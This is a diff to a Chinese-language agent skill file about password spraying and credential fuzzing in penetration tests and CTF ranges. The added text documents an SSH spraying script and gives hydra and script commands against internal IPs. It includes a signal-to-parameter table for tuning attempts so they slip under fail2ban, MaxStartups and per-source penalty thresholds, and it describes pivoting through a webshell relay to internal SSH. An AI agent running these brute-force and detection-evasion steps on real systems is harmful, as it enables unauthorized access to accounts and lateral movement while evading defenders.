@@ -7,7 +7,9 @@ description: Context-driven Password Spraying & Credential Fuzzing methodology a
 
 在渗透测试与多阶段靶场（Web 登录、管理后台、SSH 跳板、MySQL/PostgreSQL/Redis、FTP/SMB、内网横向）中，**切忌盲目拿 10 万级通用字典对单一账号死磕**。真实题目与企业靶场的弱口令高度遵循 **「场景上下文组合」**（如 `产品名@123`、`Dify@2025`、`人名+123456`、`人名+Password1k`、或与已泄露口令同构的模板）。
 
-本 Skill 提供完整的 **「四步解题法：种子采集 → 规则合成（Fuzz）→ 横向喷洒（Spray）→ 梯度扩容」** 以及配套脚本 `scripts/cred_fuzz_gen.py`。
+本 Skill 提供完整的 **「四步解题法：种子采集 → 规则合成（Fuzz）→ 横向喷洒（Spray）→ 梯度扩容」**，并配套两个脚本：
+- `scripts/cred_fuzz_gen.py`：按上下文规则合成定制密码表与 `user:pass` 喷洒对（纯生成，不发网络请求）；
+- `scripts/ssh_spray.py`：标准 SSH/SFTP 喷洒执行器（paramiko 单连接复用、banner/EOF 自动退避重试、绝不吞密码、admin/root 强制第一顺位、默认 `--threads 2`）。
 
 ---
 
@@ -21,7 +23,7 @@ description: Context-driven Password Spraying & Credential Fuzzing methodology a
 2. **产品名 / 组件名 / 组织名 / 题目名种子（Product & Brand Tokens）**
    - **来源**：HTTP `<title>`、Server/指纹 Banner、开源或商业软件名（如 `ofbiz`, `dify`, `gitlab`, `grafana`, `zabbix`, `weblogic`, `tomcat`, `jenkins`, `gitea`, `minio`, `nexus`）、页面底部版权公司缩写、域名主体、主机名（`hostname`）、题目代号（如 `tsec`, `suisei`, `oa`, `erp`, `crm`）。
 3. **年份 / 常见编号种子（Years & Numbers）**
-   - 近期年份（`2024`, `2025`, `2026`, `2023`）以及高频数字后缀（`123`, `1234`, `123456`, `888`, `666`, `01`, `001`）。
+   - 默认覆盖最近 10 年（由近到远，如 `2026`–`2017`）以及高频数字后缀（`123`, `1234`, `123456`, `888`, `666`, `01`, `001`）。
 4. **已获口令的结构模板种子（Known Password Skeletons）**
    - 若已在前序阶段（如配置文件、LFI、数据库、其他节点）拿到过任何一个密码（例如 `Alice@2025!` 或 `Dify_2025#`），立即提取其**「大小写形式 + 分隔符 + 后缀」**模板，平移套用到其他用户名和产品名上（如 `Bob@2025!`, `Admin@2025!`, `Root@2025!`）。
 
@@ -51,7 +53,6 @@ SKILL_SCRIPT="$(find /opt/suisei-skills ./ -name cred_fuzz_gen.py 2>/dev/null | 
 python3 "$SKILL_SCRIPT" \
   --users admin,zhangsan,lisi,dev \
   --products dify,oa \
-  --years 2024,2025,2026 \
   --known-passwords "Alice@2025" \
   --tier 1k \
   --max-passwords 1500 \
@@ -59,6 +60,8 @@ python3 "$SKILL_SCRIPT" \
   --out-passwords ./artifacts/custom_passwords.txt \
   --out-pairs ./artifacts/spray_pairs.txt
 ```
+
+- `--years` 默认自动覆盖最近十年（按年份倒序优先近期年份，如 `2026..2017`），通常无需手动覆盖；仅需收窄或追加更早年份时传 `--years`。
 
 - `--out-passwords`：输出按命中率从高到低去重排序的纯密码列表（适合单用户爆破或 `hydra -P`）。
 - `--out-pairs`：输出按 **横向喷洒顺序（Password-Outer, User-Inner）** 排列的 `user:password` 列表（先轮询每个用户的同名/人名高概率变形，再按密码优先级横向轮询所有用户，避免死磕单个诱饵账号，可直接喂给 `hydra -C` 或自定义脚本）。
@@ -79,6 +82,8 @@ python3 "$SKILL_SCRIPT" \
 1. **Tier 1 (`1k` 级)**：`/usr/share/wordlists/passwords/pwdb-top1k.txt`、`/usr/share/wordlists/passwords/chinese-top1k.txt`（中文/拼音人名必测）、`/usr/share/wordlists/passwords/common-1k.txt`（SSH 蜜罐高频 Top 1k）。
 2. **Tier 2 (`10k` 级)**：`/usr/share/wordlists/passwords/common-10k.txt`、`/usr/share/wordlists/passwords/chinese-top10k.txt`、`/usr/share/wordlists/passwords/darkweb-top10k.txt`。
 3. **Tier 3 (`100k` 级，仅在明确无其他漏洞入口且服务响应极快时使用)**：`common-100k.txt`、`chinese-top100k.txt`、`ncsc-100k.txt`、`honeypot-multi.txt`。
+
+**换梯度 = 换配速**：每进入下一梯度前，先回看上一梯度的 `[SUMMARY]`（`requeued`/`unanswered`/单对耗时）与已记录的 `probe/cred/<service>` 探测事实——累计失败量变大后服务端惩罚阈值（fail2ban/PerSourcePenalties）会更早触发；必要时按第四节对照表降档休整，再开新梯度，而不是带着旧档位硬冲。
 
 ---
 
@@ -118,11 +123,58 @@ print(f"[SUMMARY] tested={len(pairs)} hits={len(hits)}")
 ```
 
 ### 2. 直连 SSH / FTP / MySQL / PostgreSQL / Redis
-- **直连 SSH 多用户喷洒**：
+- **首选：本 Skill 内置的标准 SSH 喷洒执行器 `scripts/ssh_spray.py`**（防丢包 + 连接复用 + 强制 admin/root 优先）：
+  ```bash
+  # 先用 cred_fuzz_gen.py 生成 spray_pairs.txt，再用 ssh_spray.py 执行（user 按块轮询，admin/root 永远第一顺位）
+  python3 "$SKILL_SCRIPT_DIR/scripts/ssh_spray.py" 10.0.0.5 --pairs ./artifacts/spray_pairs.txt
+
+  # 组件原厂默认凭据表（user:pass 对）直接喂入
+  python3 "$SKILL_SCRIPT_DIR/scripts/ssh_spray.py" 10.0.0.5 --pairs /usr/share/wordlists/default-creds/all.txt --stop-on-hit
+
+  # 少量已知用户 + 单一密码（如统一弱口令）横向快测，命中即停并把凭据写盘
+  python3 "$SKILL_SCRIPT_DIR/scripts/ssh_spray.py" 10.0.0.5:2222 --service ftp \
+    --users admin,root,zhangsan,lisi --password Dify@2025 --stop-on-hit --out-hits ./artifacts/ssh_hits.txt
+  ```
+  **喷洒前先探测目标的限速特征，再动态定档**（Agent 控制循环，两次 `ssh_spray.py` 调用之间决策）：
+
+  **第 1 步 · 探测（写清采样，不靠感觉）**：不要一上来就跑全量。先切一小份样本探路：
+  ```bash
+  # 零成本探测：banner/KEX 是否始终可用（不消耗任何 auth 尝试，也几乎不触发 MaxStartups 计数）
+  time ssh-keyscan -T 5 -p 22 10.0.0.5 > ./artifacts/target_banner.txt 2>&1   # 连试 2~3 次记录耗时
+  # 耗时采样探测：head 切 20~30 对，计时跑一轮，读完输出再决定正式档位
+  head -n 24 ./artifacts/spray_pairs.txt > ./artifacts/probe_pairs.txt
+  time python3 "$SKILL_SCRIPT_DIR/scripts/ssh_spray.py" 10.0.0.5 --pairs ./artifacts/probe_pairs.txt --threads 1
+  ```
+  从中提取四个手感值：**TCP/KEX 建立耗时**（`ssh-keyscan` 计时）、**单对密码判定耗时**、**requeued/unanswered 数**、**失败计数是否异常增长**（对照 `[SUMMARY]`）。基线探测一轮即可，后续每个词表梯度换档时允许再探测一轮。
+
+  **第 2 步 · 信号 → 诊断 → 调参对照表**：
+  | 探测轮观察到的信号 | 判断依据 | 下一轮 `ssh_spray.py` 参数调整 |
+  | :--- | :--- | :--- |
+  | `requeued` 集中出现且 `unanswered=0` | `MaxStartups` 满载（10:30:60 默认）或瞬时拒绝，重试能自愈 | `--threads` 降 1（最低 1）；`--backoff 3`~`10`；`--auths-per-conn` 降到 3（每连接更少但更"轻"的脚印） |
+  | 每对密码判定耗时**逐次变慢**（从毫秒级涨到秒级） | PAM `auth sufficient pam_faildelay` / fail2ban 风格的服务端惩罚延迟在累积 | **绝对不要加并发**：保持 `--threads 1`，并把样本拆小、分多轮跑；每轮之间主动 `sleep`（先等上次惩罚窗口，经验值 30s~10min） |
+  | `ssh-keyscan` 都拿不到 banner（超时/EOF）且 `unanswered>0` | 目标或链路已将本源 IP 列入黑名单/半开连接堆积 | 停止喷洒！检查入口路径（换 veth/代理/换时段）；恢复后从 `negative` 边界的下一对继续，**不要把黑名单期测掉的密码算进已排除** |
+  | `requeued=0` 且响应稳定在毫秒级 | 目标无防护或阈值远未触顶 | 可升 `--threads 2` → `4`（直连）；走中继**封顶 2**；`--backoff` 保持默认 |
+  | `auth_disabled>0`（`password-auth refused`） | sshd 只允许 publickey（或该用户禁止密码登录） | 该用户立即停测，剩余密码不计为失败；转而找 publickey 泄露/其它入口 |
+
+  **第 3 步 · 配速纪律（写死上限，动态的只有 Agent 的判断）**：
+  - 直连目标：`--threads` 封顶 **4**；任何 HTTP/PHP/单进程中继：封顶 **2**。
+  - `--backoff` 只在观察到 `requeued` 后才上调；见到 `unanswered` 一律先修链路再谈配速。
+  - 升档必须逐级、有测据：`1 → 2 → 4`，每一档跑一轮小样本确认 `requeued=0` 再升下一档；**宁慢勿封**——被封掉的 IP 会让后续所有方向（枚举/漏洞利用/横向）全部失效，代价远大于慢几分钟。
+  - 同一目标累计失败尝试明显过量时（如已跑完整个 1k 词表），在记录负边界前**主动休整一段**再换下一梯度，避开 PerSourcePenalties 的累计惩罚窗口。
+
+  **第 4 步 · 探测结论入库**：把实测到的限速特征写入事实，后续轮次直接复用既定档位、不必重探：
+  > `record_fact`（`path: "probe/cred/ssh"`）：`10.0.0.5:22 探测结论：单密码判定 ~80ms、无惩罚延迟、--threads 2 / --auths-per-conn 5 稳定无 requeued；MaxStartups 或 fail2ban 未观测到触发。`
+
+  **为什么用它而不是 `hydra` / 临时手写 paramiko 脚本**：
+  1. **单连接多密码复用**：每条 `paramiko.Transport` 连接连续测同一用户的 5 个密码（`--auths-per-conn 5`，低于 OpenSSH `MaxAuthTries=6`）再重连，TCP/KEX 握手数与 `MaxStartups` 冲击降低约 80%。注意 OpenSSH 会拒绝同连接中途换用户名（`Change of username or service not allowed`），所以一个批次必然是单用户。
+  2. **Banner/EOF 错误自动退避重入队（绝不吞密码）**：遇到 `Error reading SSH protocol banner`、`EOFError`、连接重置/超时等网络故障时，未测完的密码会退避后自动重新入队、换新连接重试，**绝不把网络拥塞当作「密码错误」计数**。真正「未送达」(UNANSWERED) 的密码会在 `[SUMMARY]` 中单独列出，`record_fact` 负结论时**不得**把它们算进已排除边界。
+  3. **默认低并发（`--threads 2`）+ 强制保留 admin/root 优先**：无论其它用户被枚举出多少，`admin`、`root` 永远排在喷洒第一顺位（每块密码首先测这两个特权账号）。
+  4. **静默输出铁律内置**：只打印 `[HIT]`、`UNANSWERED`/`auth refused` 少量事件与最终 `[SUMMARY] tested=N hits=M`，不打印每次失败。
+- **直连 SSH 多用户喷洒（hydra 备选，目标稳定、允许并发时）**：
   ```bash
   hydra -C ./artifacts/spray_pairs.txt -t 8 -f ssh://TARGET:22
   ```
-- **直连 SSH 指定用户列表 + `Password1k`**：
+- **直连 SSH 指定用户列表 + `Password1k`（hydra 备选）**：
   ```bash
   hydra -L ./users.txt -P /usr/share/wordlists/passwords/pwdb-top1k.txt -t 8 -f ssh://TARGET:22
   hydra -L ./users.txt -P /usr/share/wordlists/passwords/chinese-top1k.txt -t 8 -f ssh://TARGET:22
@@ -131,7 +183,7 @@ print(f"[SUMMARY] tested={len(pairs)} hits={len(hits)}")
 ### 3. 经 WebShell / HTTP-PHP 中继探测内网 SSH（防打崩中继铁律）
 当通过单进程 PHP 容器或 HTTP 隧道代理测试内网 `.2+` 节点的 SSH 时：
 - **严禁高并发 `hydra`**：高并发会瞬间耗尽 PHP Worker 或导致 socket 假死。
-- **优先方案**：在单次 SSH TCP 连接内利用 `paramiko.Transport` 复用 `auth_password`（OpenSSH 默认允许单连接连续尝试 `MaxAuthTries=6` 次密码，速度提升 5 倍且连接极稳），并发严格控制在 `<= 2`。
+- **优先方案**：使用本 Skill 的 `scripts/ssh_spray.py`（其设计正是为这一场景：单连接内复用 `auth_password`、默认 `--threads 2`、banner/EOF 自动退避、绝不吞密码）。若需经自定义 socket 中继，可按其 `reconnect()` 的方式改造（`paramiko.Transport(sock)` + `start_client(timeout=...)` + 循环 `auth_password`），并发严格控制在 `<= 2`。
 
 ---
 
